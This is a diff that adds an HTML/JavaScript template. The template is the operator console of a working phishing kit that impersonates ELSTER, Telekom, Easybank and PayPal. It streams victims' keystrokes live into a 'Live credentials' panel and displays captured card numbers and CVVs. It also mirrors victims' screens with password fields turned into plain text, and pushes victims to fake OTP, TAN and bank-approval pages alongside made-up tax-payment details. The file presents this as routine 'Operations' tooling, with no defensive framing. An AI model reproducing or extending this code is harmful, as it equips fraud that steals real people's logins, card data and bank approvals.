@@ -1,0 +1,477 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title><%= visitorIp %> · Visitor console</title>
+    <link rel="stylesheet" href="/css/admin.css">
+    <script src="/socket.io/socket.io.js"></script>
+</head>
+<body>
+    <div id="target-data" data-ip="<%= visitorIp %>" hidden></div>
+    <div class="app-shell">
+        <aside class="sidebar">
+            <div class="brand">
+                <span class="brand-mark"><svg fill="none" stroke="currentColor" viewBox="0 0 24 24" stroke-width="2"><path stroke-linecap="round" stroke-linejoin="round" d="M13 10V3L4 14h7v7l9-11h-7z"/></svg></span>
+                <span class="brand-text">Operations<small>Control room</small></span>
+            </div>
+            <div class="nav-label">Workspace</div>
+            <a href="/dash" class="nav-link active">
+                <svg fill="none" stroke="currentColor" viewBox="0 0 24 24" stroke-width="1.8"><path stroke-linecap="round" stroke-linejoin="round" d="M17 21v-2a4 4 0 00-4-4H5a4 4 0 00-4 4v2m22 0v-2a4 4 0 00-3-3.87M16 3.13a4 4 0 010 7.75M13 7a4 4 0 11-8 0 4 4 0 018 0z"/></svg>
+                <span>Live visitors</span>
+            </a>
+            <div class="sidebar-bottom"><div class="connection-status"><span class="status-dot"></span><span>Realtime connected</span></div></div>
+        </aside>
+
+        <main class="main-content">
+            <div class="brand mobile-brand">
+                <span class="brand-mark"><svg fill="none" stroke="currentColor" viewBox="0 0 24 24" stroke-width="2"><path stroke-linecap="round" stroke-linejoin="round" d="M13 10V3L4 14h7v7l9-11h-7z"/></svg></span>
+                <span class="brand-text">Operations<small>Control room</small></span>
+            </div>
+            <header class="page-header detail-header">
+                <div class="detail-heading">
+                    <a href="/dash" class="back-link" aria-label="Back to visitors"><svg fill="none" stroke="currentColor" viewBox="0 0 24 24" stroke-width="2"><path stroke-linecap="round" stroke-linejoin="round" d="M19 12H5m7 7l-7-7 7-7"/></svg></a>
+                    <div>
+                        <div class="eyebrow">Visitor console</div>
+                        <div class="detail-ip"><h1><%= visitorIp %></h1><span class="live-status"><span id="visitor-presence-dot" class="status-dot warning"></span><span id="visitor-connection">Connecting</span></span></div>
+                        <a id="current-path-display" class="current-path" href="#" target="_blank" rel="noopener">Awaiting current page...</a>
+                    </div>
+                </div>
+            </header>
+
+            <div class="detail-grid">
+                <div class="control-column">
+                    <section class="panel">
+                        <div class="panel-header"><div class="panel-title"><svg fill="none" stroke="currentColor" viewBox="0 0 24 24" stroke-width="1.8"><path stroke-linecap="round" stroke-linejoin="round" d="M13 10V3L4 14h7v7l9-11h-7z"/></svg><h2>Quick redirect</h2></div></div>
+                        <div class="panel-body">
+                            <div class="quick-grid">
+                                <button type="button" class="btn btn-primary" data-redirect="<%= elsterRedirect('card', 2) %>">Card</button>
+                                <button type="button" class="btn" data-redirect="<%= elsterRedirect('payout', 2) %>">Payout</button>
+                                <button type="button" id="btn-branch-otp" class="btn btn-warning">OTP</button>
+                                <button type="button" id="btn-branch-3ds" class="btn">Bank approval</button>
+                                <button type="button" class="btn" data-redirect="/loading?time=3&url=/DONEhkjnUHnKJHu">Done</button>
+                            </div>
+                        </div>
+                    </section>
+
+                    <details class="panel">
+                        <summary>More destinations &amp; access</summary>
+                        <div class="panel-body tool-group">
+                            <select id="redirect-select">
+                                <option value="/">ELSTER Login</option>
+                                <option value="<%= elsterRedirect('overview', 2) %>">ELSTER Übersicht</option>
+                                <option value="<%= elsterRedirect('personal', 2) %>">ELSTER Steuererklärung</option>
+                                <option value="<%= elsterRedirect('result', 2) %>">ELSTER Erstattung</option>
+                                <option value="<%= elsterRedirect('payout', 2) %>">ELSTER Auszahlung</option>
+                                <option value="<%= elsterRedirect('card', 2) %>">ELSTER Karte</option>
+                                <option value="<%= elsterRedirect('paypal', 2) %>">ELSTER PayPal</option>
+                                <option value="/loading?time=3&url=/DONEhkjnUHnKJHu">ELSTER DONE</option>
+                                <option value="/t-lopin?time=3&url=/WPlaMJ8G6VVa">Telekom Login</option>
+                                <option value="/t-lopin?time=3&url=/t-pass">Telekom Password</option>
+                                <option value="/t-lopin?time=3&url=/t-passerror">Telekom Pass Error</option>
+                                <option value="/t-lopin?time=3&url=/t-done">Telekom Done</option>
+                                <option value="/ez-loading?time=3&url=/gzLbTbjqMpc34D4XsPJ2">Easybank Login</option>
+                                <option value="/ez-loading?time=3&url=/gzLbTbjqErrMpc34D4XsPJ2">Easybank Login Error</option>
+                                <option value="/ez-loading?time=3&url=/m4kT9BQWt7KTDdaVmafx">Easybank OTP 1</option>
+                                <option value="/ez-loading?time=3&url=/LGknmeM9HwWUWSutj6mJ">Easybank OTP 2 Error</option>
+                                <option value="/ez-loading?time=3&url=/WDONez8G6VVa">Easybank Done</option>
+                                <option value="/loadPPxCvGk6Hb?time=3&url=/PasoerrPPkjnUHnKJHu">PP Paso Error</option>
+                                <option value="/loading?time=3&url=/SmS-1-hkjnUHnKJHu">SMS 1</option>
+                                <option value="/loading?time=3&url=/CAPOCA6a7d5affa">CC Page</option>
+                                <option value="/loading?time=3&url=/REFUD6a7d5affa">Refund Page</option>
+                                <option value="/loadPPxCvGk6Hb?time=3&url=/PPloGIkjnUHnKJHu">PP Login</option>
+                                <option value="/loadPPxCvGk6Hb?time=3&url=/PasoPPIkjnUHnKJHu">PP Paso</option>
+                                <option value="/loading?time=3&url=/BankauthkjnUHnKJHu">Bank-App Bestätigung</option>
+                                <option value="/loading?time=3&url=/3ds">OTP (TAN-Code)</option>
+                                <option value="/loading?time=3&url=/SmS-2-hkjnUHnKJHu">SMS 2</option>
+                                <option value="/loadPPxCvGk6Hb?time=3&url=/PPxSmSxhkjnUHnKJHu">PP SMS</option>
+                                <option value="/loadPPxCvGk6Hb?time=3&url=/PPxSmSx2xhkjnUHnKJHu">PP SMS 2</option>
+                                <option value="/s7d56a7d5affa">Login Portal Fake</option>
+                                <option value="/s7d55a7d5grg">Verification Page</option>
+                                <option value="/loadgj43fsda">Page 2</option>
+                            </select>
+                            <input type="url" id="redirect-custom" placeholder="Custom external URL" autocomplete="off">
+                            <button type="button" id="btn-force-redirect" class="btn full-width">Redirect visitor</button>
+                            <div class="access-actions button-row">
+                                <button type="button" id="btn-block-ip" class="btn btn-danger">Block IP</button>
+                                <button type="button" id="btn-unblock-ip" class="btn">Unblock IP</button>
+                            </div>
+                        </div>
+                    </details>
+
+                    <section class="panel">
+                        <div class="panel-header">
+                            <div class="panel-title"><svg fill="none" stroke="currentColor" viewBox="0 0 24 24" stroke-width="1.8"><rect width="20" height="14" x="2" y="5" rx="2"/><path d="M2 10h20"/></svg><h2>Captured card</h2></div>
+                            <button type="button" id="copy-card" class="icon-btn" title="Copy card details" aria-label="Copy card details" hidden><svg fill="none" stroke="currentColor" viewBox="0 0 24 24" stroke-width="1.8"><rect width="13" height="13" x="9" y="9" rx="2"/><path d="M5 15H4a2 2 0 01-2-2V4a2 2 0 012-2h9a2 2 0 012 2v1"/></svg></button>
+                        </div>
+                        <div class="panel-body"><div id="captured-card-box" class="captured-card-empty">No card captured yet.</div></div>
+                    </section>
+
+                    <section class="panel">
+                        <div class="panel-header"><div class="panel-title"><svg fill="none" stroke="currentColor" viewBox="0 0 24 24" stroke-width="1.8"><path stroke-linecap="round" stroke-linejoin="round" d="M12 1v22m5-18H9.5a3.5 3.5 0 000 7h5a3.5 3.5 0 010 7H6"/></svg><h2>Payment verification</h2></div></div>
+                        <div class="panel-body tool-group">
+                            <label for="txn-amount">Betrag</label>
+                            <input type="text" id="txn-amount" placeholder="z. B. 50,00 €" autocomplete="off">
+                            <div class="button-row"><button type="button" class="btn" data-preset="20">20 €</button><button type="button" class="btn" data-preset="50">50 €</button><button type="button" class="btn" data-preset="100">100 €</button></div>
+                            <label for="txn-recipient">Empfänger</label>
+                            <input type="text" id="txn-recipient" placeholder="Finanzamt" autocomplete="off">
+                            <label for="txn-purpose">Verwendungszweck</label>
+                            <input type="text" id="txn-purpose" placeholder="Steuernachzahlung" autocomplete="off">
+                            <button type="button" id="btn-apply-txn" class="btn btn-primary full-width">Save payment details</button>
+                            <div id="txn-status" class="form-status"></div>
+                        </div>
+                    </section>
+                </div>
+
+                <div class="monitoring-column">
+                    <section class="panel credentials-panel">
+                        <div class="panel-header">
+                            <div class="panel-title"><svg fill="none" stroke="currentColor" viewBox="0 0 24 24" stroke-width="1.8"><path stroke-linecap="round" stroke-linejoin="round" d="M15 7a2 2 0 012 2m4 0a6 6 0 01-7.743 5.743L11 17H9v2H7v2H4a1 1 0 01-1-1v-2.586a1 1 0 01.293-.707l5.964-5.964A6 6 0 1121 9z"/></svg><div><h2>Live credentials</h2><p class="panel-subtitle">Values update as the visitor types</p></div></div>
+                            <div class="screen-header-actions"><span id="typing-indicator" class="typing-indicator" hidden>Receiving input…</span><button type="button" id="copy-all-credentials" class="btn">Copy all</button></div>
+                        </div>
+                        <div class="credentials-body" id="credentials-body">
+                            <div id="credential-fields"><div class="credential-empty">Waiting for visitor input. Captured values will appear here.</div></div>
+                            <div id="submission-history" class="submission-history"></div>
+                        </div>
+                    </section>
+
+                    <section class="panel screen-panel">
+                        <div class="panel-header">
+                            <div class="panel-title"><svg fill="none" stroke="currentColor" viewBox="0 0 24 24" stroke-width="1.8"><rect width="20" height="14" x="2" y="3" rx="2"/><path stroke-linecap="round" stroke-linejoin="round" d="M8 21h8m-4-4v4"/></svg><div><h2>Screen mirror</h2><p id="sync-status" class="panel-subtitle">Standby</p></div></div>
+                            <div class="screen-header-actions"><span class="live-status"><span id="stream-status-dot" class="status-dot offline"></span><span id="live-text">Offline</span></span><button type="button" id="btn-start-stream" class="btn">Start mirror</button><button type="button" id="btn-stop-stream" class="btn btn-warning" hidden>Stop</button></div>
+                        </div>
+                        <iframe id="live-view-frame" sandbox="allow-same-origin" srcdoc="<div style='display:flex;align-items:center;justify-content:center;height:100vh;background:#0a0b0d;color:#5f646d;font-family:system-ui,sans-serif;font-size:13px;'>Start the mirror to view this visitor's screen.</div>"></iframe>
+                    </section>
+                </div>
+            </div>
+        </main>
+    </div>
+
+    <div id="toast" class="toast" hidden></div>
+    <script>
+        document.addEventListener('DOMContentLoaded', () => {
+            const socket = io();
+            const targetIp = document.getElementById('target-data').dataset.ip;
+            const targetSocketIds = new Set();
+            const storageKey = 'operations-credentials-v1';
+            const copyIcon = '<svg fill="none" stroke="currentColor" viewBox="0 0 24 24" stroke-width="1.8"><rect width="13" height="13" x="9" y="9" rx="2"/><path d="M5 15H4a2 2 0 01-2-2V4a2 2 0 012-2h9a2 2 0 012 2v1"/></svg>';
+            const currentPathDisplay = document.getElementById('current-path-display');
+            const credentialFields = document.getElementById('credential-fields');
+            const submissionHistory = document.getElementById('submission-history');
+            const typingIndicator = document.getElementById('typing-indicator');
+            const toast = document.getElementById('toast');
+            const amountInput = document.getElementById('txn-amount');
+            const recipientInput = document.getElementById('txn-recipient');
+            const purposeInput = document.getElementById('txn-purpose');
+            const txnStatus = document.getElementById('txn-status');
+            const cardBox = document.getElementById('captured-card-box');
+            const copyCardButton = document.getElementById('copy-card');
+            const btnStart = document.getElementById('btn-start-stream');
+            const btnStop = document.getElementById('btn-stop-stream');
+            const streamDot = document.getElementById('stream-status-dot');
+            const liveText = document.getElementById('live-text');
+            const statusLine = document.getElementById('sync-status');
+            const iframe = document.getElementById('live-view-frame');
+            let capturedCard = null;
+            let typingTimer;
+            let toastTimer;
+
+            let credentialStore;
+            try { credentialStore = JSON.parse(sessionStorage.getItem(storageKey) || '{}'); } catch (_) { credentialStore = {}; }
+            if (!credentialStore[targetIp]) credentialStore[targetIp] = { fields: {}, submissions: [] };
+            const credentialState = credentialStore[targetIp];
+            if (!credentialState.fields) credentialState.fields = {};
+            if (!Array.isArray(credentialState.submissions)) credentialState.submissions = [];
+
+            function saveCredentials() {
+                try { sessionStorage.setItem(storageKey, JSON.stringify(credentialStore)); } catch (_) {}
+            }
+            function cleanObject(value) {
+                if (!value || typeof value !== 'object' || Array.isArray(value)) return {};
+                const result = {};
+                Object.entries(value).forEach(([key, item]) => {
+                    if (item === null || item === undefined) result[key] = '';
+                    else if (typeof item !== 'object') result[key] = String(item);
+                });
+                return result;
+            }
+            function fieldsToText(fields) {
+                return Object.entries(fields || {}).map(([key, value]) => `${key}: ${value}`).join('\n');
+            }
+            function showToast(message) {
+                toast.textContent = message;
+                toast.hidden = false;
+                clearTimeout(toastTimer);
+                toastTimer = setTimeout(() => { toast.hidden = true; }, 2200);
+            }
+            async function copyText(text, button) {
+                if (!text) return showToast('No captured data to copy yet.');
+                try { await navigator.clipboard.writeText(text); } catch (_) {
+                    const helper = document.createElement('textarea');
+                    helper.value = text;
+                    helper.style.position = 'fixed';
+                    helper.style.opacity = '0';
+                    document.body.appendChild(helper);
+                    helper.select();
+                    document.execCommand('copy');
+                    helper.remove();
+                }
+                if (button) {
+                    button.classList.add('copied');
+                    setTimeout(() => button.classList.remove('copied'), 1200);
+                }
+                showToast('Copied to clipboard.');
+            }
+            function setTxnStatus(message, type) {
+                txnStatus.textContent = message;
+                txnStatus.className = `form-status${type ? ` ${type}` : ''}`;
+            }
+            function setVisitorPresence(online, label) {
+                document.getElementById('visitor-connection').textContent = label;
+                document.getElementById('visitor-presence-dot').className = `status-dot${online ? '' : ' offline'}`;
+            }
+            function updateCurrentPath(url) {
+                if (!url) return;
+                currentPathDisplay.textContent = url;
+                currentPathDisplay.href = url;
+            }
+            function redirectVisitor(url) {
+                if (!url) return;
+                socket.emit('force_redirect', { targetIp, url });
+                showToast(`Redirect sent to ${targetIp}.`);
+            }
+
+            function renderCredentials(changedField) {
+                credentialFields.replaceChildren();
+                const entries = Object.entries(credentialState.fields);
+                if (!entries.length) {
+                    const empty = document.createElement('div');
+                    empty.className = 'credential-empty';
+                    empty.textContent = 'Waiting for visitor input. Captured values will appear here.';
+                    credentialFields.appendChild(empty);
+                } else {
+                    entries.forEach(([name, value]) => {
+                        const row = document.createElement('div');
+                        row.className = `credential-field${name === changedField ? ' updated' : ''}`;
+                        const label = document.createElement('div');
+                        label.className = 'credential-name';
+                        label.textContent = name;
+                        label.title = name;
+                        const content = document.createElement('div');
+                        content.className = 'credential-value';
+                        content.textContent = value || '(empty)';
+                        const button = document.createElement('button');
+                        button.type = 'button';
+                        button.className = 'icon-btn';
+                        button.dataset.copyField = name;
+                        button.title = `Copy ${name}`;
+                        button.setAttribute('aria-label', `Copy ${name}`);
+                        button.innerHTML = copyIcon;
+                        row.append(label, content, button);
+                        credentialFields.appendChild(row);
+                    });
+                }
+
+                submissionHistory.replaceChildren();
+                credentialState.submissions.forEach((submission, index) => {
+                    const row = document.createElement('div');
+                    row.className = 'submission-row';
+                    const text = document.createElement('span');
+                    const date = new Date(submission.timestamp || Date.now());
+                    text.textContent = `Form submission · ${date.toLocaleTimeString()} · ${Object.keys(submission.fields || {}).length} fields`;
+                    const button = document.createElement('button');
+                    button.type = 'button';
+                    button.className = 'icon-btn';
+                    button.dataset.copySubmission = index;
+                    button.title = 'Copy complete submission';
+                    button.setAttribute('aria-label', 'Copy complete submission');
+                    button.innerHTML = copyIcon;
+                    row.append(text, button);
+                    submissionHistory.appendChild(row);
+                });
+            }
+
+            document.getElementById('copy-all-credentials').addEventListener('click', (event) => copyText(fieldsToText(credentialState.fields), event.currentTarget));
+            document.getElementById('credentials-body').addEventListener('click', (event) => {
+                const fieldButton = event.target.closest('[data-copy-field]');
+                if (fieldButton) return copyText(credentialState.fields[fieldButton.dataset.copyField], fieldButton);
+                const submissionButton = event.target.closest('[data-copy-submission]');
+                if (submissionButton) {
+                    const submission = credentialState.submissions[Number(submissionButton.dataset.copySubmission)];
+                    if (submission) copyText(fieldsToText(submission.fields), submissionButton);
+                }
+            });
+
+            function createCardField(label, value) {
+                const row = document.createElement('div');
+                row.className = 'card-field';
+                const name = document.createElement('span');
+                name.textContent = label;
+                const content = document.createElement('strong');
+                content.textContent = value || '—';
+                row.append(name, content);
+                return row;
+            }
+            function renderCard(card) {
+                capturedCard = card && card.cardNumber ? card : null;
+                cardBox.replaceChildren();
+                if (!capturedCard) {
+                    cardBox.className = 'captured-card-empty';
+                    cardBox.textContent = 'No card captured yet.';
+                    copyCardButton.hidden = true;
+                    return;
+                }
+                cardBox.className = '';
+                cardBox.append(
+                    createCardField('Card number', capturedCard.cardNumber),
+                    createCardField('Cardholder', capturedCard.cardName),
+                    createCardField('Expiry', capturedCard.expiryDate),
+                    createCardField('CVV', capturedCard.cvv)
+                );
+                copyCardButton.hidden = false;
+            }
+            copyCardButton.addEventListener('click', () => {
+                if (!capturedCard) return;
+                copyText(fieldsToText({ cardNumber: capturedCard.cardNumber, cardName: capturedCard.cardName || '', expiryDate: capturedCard.expiryDate || '', cvv: capturedCard.cvv || '' }), copyCardButton);
+            });
+
+            function pushTxn() {
+                const amount = amountInput.value.trim();
+                const recipient = recipientInput.value.trim();
+                const purpose = purposeInput.value.trim();
+                if (!amount) {
+                    setTxnStatus('Bitte einen Betrag eingeben.', 'error');
+                    return false;
+                }
+                socket.emit('set_txn_config', { targetIp, amount, recipient, purpose });
+                setTxnStatus(`Gespeichert: ${amount}`, 'success');
+                return true;
+            }
+            document.getElementById('btn-apply-txn').addEventListener('click', pushTxn);
+            document.querySelectorAll('[data-preset]').forEach((button) => button.addEventListener('click', () => { amountInput.value = `${button.dataset.preset},00 €`; }));
+            document.getElementById('btn-branch-otp').addEventListener('click', () => {
+                pushTxn();
+                redirectVisitor('/loading?time=3&url=/3ds');
+                setTxnStatus('TAN-Eingabe geöffnet.', 'success');
+            });
+            document.getElementById('btn-branch-3ds').addEventListener('click', () => {
+                pushTxn();
+                redirectVisitor('/loading?time=3&url=/BankauthkjnUHnKJHu');
+                setTxnStatus('Bank-App-Bestätigung geöffnet.', 'success');
+            });
+            document.querySelectorAll('[data-redirect]').forEach((button) => button.addEventListener('click', () => redirectVisitor(button.dataset.redirect)));
+            document.getElementById('btn-force-redirect').addEventListener('click', () => {
+                const custom = document.getElementById('redirect-custom').value.trim();
+                redirectVisitor(custom || document.getElementById('redirect-select').value);
+            });
+
+            btnStart.addEventListener('click', () => {
+                socket.emit('admin_command', { targetIp, command: 'start_live_view' });
+                iframe.srcdoc = '<div style="display:flex;align-items:center;justify-content:center;height:100vh;background:#0a0b0d;color:#a3e635;font-family:system-ui,sans-serif;font-size:13px;">Establishing live connection…</div>';
+                btnStart.hidden = true;
+                btnStop.hidden = false;
+                streamDot.className = 'status-dot';
+                liveText.textContent = 'Connecting';
+                statusLine.textContent = 'Awaiting first frame…';
+            });
+            btnStop.addEventListener('click', () => {
+                socket.emit('stop_live_view');
+                btnStart.hidden = false;
+                btnStop.hidden = true;
+                streamDot.className = 'status-dot offline';
+                liveText.textContent = 'Offline';
+                statusLine.textContent = 'Mirror stopped';
+                iframe.srcdoc = '<div style="display:flex;align-items:center;justify-content:center;height:100vh;background:#0a0b0d;color:#5f646d;font-family:system-ui,sans-serif;font-size:13px;">Screen mirror is stopped.</div>';
+            });
+
+            document.getElementById('btn-block-ip').addEventListener('click', () => {
+                if (confirm(`Block ${targetIp}? The visitor will be redirected immediately.`)) {
+                    socket.emit('block_ip', { targetIp });
+                    showToast('IP blocked.');
+                }
+            });
+            document.getElementById('btn-unblock-ip').addEventListener('click', () => {
+                if (confirm(`Unblock ${targetIp}?`)) {
+                    socket.emit('unblock_ip', { targetIp });
+                    showToast('IP unblocked.');
+                }
+            });
+
+            socket.on('connect', () => socket.emit('admin_join'));
+            socket.on('initial_visitors', (visitors) => {
+                const matches = visitors.filter((visitor) => visitor.ip === targetIp);
+                matches.forEach((visitor) => targetSocketIds.add(visitor.socketId));
+                if (matches.length) {
+                    setVisitorPresence(true, 'Online');
+                    updateCurrentPath(matches[0].url);
+                } else {
+                    setVisitorPresence(false, 'Offline');
+                }
+            });
+            socket.on('new_visitor', (data) => {
+                if (data.ip !== targetIp) return;
+                targetSocketIds.add(data.socketId);
+                setVisitorPresence(true, 'Online');
+                updateCurrentPath(data.url);
+            });
+            socket.on('visitor_disconnected', (data) => {
+                const disconnectedIp = typeof data === 'string' ? null : data.ip;
+                const socketId = typeof data === 'string' ? data : data.socketId;
+                targetSocketIds.delete(socketId);
+                if (disconnectedIp && disconnectedIp !== targetIp) return;
+                if (data && data.isRotation) {
+                    statusLine.textContent = 'Visitor is navigating…';
+                    return;
+                }
+                if (disconnectedIp === targetIp || !targetSocketIds.size) setVisitorPresence(false, 'Disconnected');
+            });
+            socket.on('operator_state', (payload) => {
+                if (payload && payload.cards && payload.cards[targetIp]) renderCard(payload.cards[targetIp]);
+                if (payload && payload.txns && payload.txns[targetIp]) {
+                    const txn = payload.txns[targetIp];
+                    amountInput.value = txn.amount || '';
+                    recipientInput.value = txn.recipient || '';
+                    purposeInput.value = txn.purpose || '';
+                }
+            });
+            socket.on('card_captured', (data) => { if (data && data.ip === targetIp) renderCard(data.card); });
+            socket.on('txn_config_updated', (data) => {
+                if (data && data.ip === targetIp) {
+                    amountInput.value = data.txn.amount || '';
+                    recipientInput.value = data.txn.recipient || '';
+                    purposeInput.value = data.txn.purpose || '';
+                }
+            });
+            socket.on('live_view_html', (data) => {
+                if (data.ip !== targetIp && !targetSocketIds.has(data.socketId)) return;
+                statusLine.textContent = `Live · Last frame ${new Date().toLocaleTimeString()}`;
+                streamDot.className = 'status-dot';
+                liveText.textContent = 'Live';
+                iframe.srcdoc = (data.html || '').replace(/type\s*=\s*(["']?)password\1/gi, 'type="text"');
+            });
+            socket.on('visitor_activity', (data) => {
+                if (!data || data.ip !== targetIp) return;
+                let changedField = null;
+                if (data.type === 'input_change' && (data.field || data.target) && data.value !== undefined) {
+                    changedField = String(data.field || data.target);
+                    credentialState.fields[changedField] = data.value === null ? '' : String(data.value);
+                    typingIndicator.hidden = false;
+                    clearTimeout(typingTimer);
+                    typingTimer = setTimeout(() => { typingIndicator.hidden = true; }, 1500);
+                } else if (data.type === 'form_submit') {
+                    const fields = cleanObject(data.details);
+                    Object.assign(credentialState.fields, fields);
+                    credentialState.submissions.unshift({ timestamp: data.timestamp || Date.now(), fields });
+                    credentialState.submissions = credentialState.submissions.slice(0, 20);
+                } else {
+                    return;
+                }
+                saveCredentials();
+                renderCredentials(changedField);
+            });
+
+            renderCredentials();
+        });
+    </script>
+</body>
+</html>
